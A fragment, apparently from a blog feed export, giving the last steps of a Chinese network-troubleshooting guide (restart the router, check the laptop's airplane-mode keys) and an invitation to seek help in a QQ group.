-<p><img data-src="https://ae01.alicdn.com/kf/U36a95d91aac64dc88e2f2f958238c25eC.jpg" alt="img" /><img data-src="https://ae01.alicdn.com/kf/Ua12e86a04fbb4ebabb9af935b4b6f1a74.jpg" alt="img" /><br />
-9. 重启路由器<br />
- 10. 笔记本电脑请按下 fn + 飞行模式图标或者 fn + 网络图标，看是否有网络，或者看您笔记本有没有物理按键禁用了网络。<br />
-如上解决方案，能解决百分之 99 的系统网络问题，若还是不行，可以尝试重装系统亦或者联系解决<br />
-如果您要联系解决，请务必跟进 1，2，3，4，6 发到群（325100701）里或者到问答社区提交问题 (<span class="exturl" data-url="aHR0cDovL2ltYWdlLndhd2FjbS5jb20=">image.wawacm.com</span>)!</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>网络</tag>
       </tags>
   </entry>
   <entry>
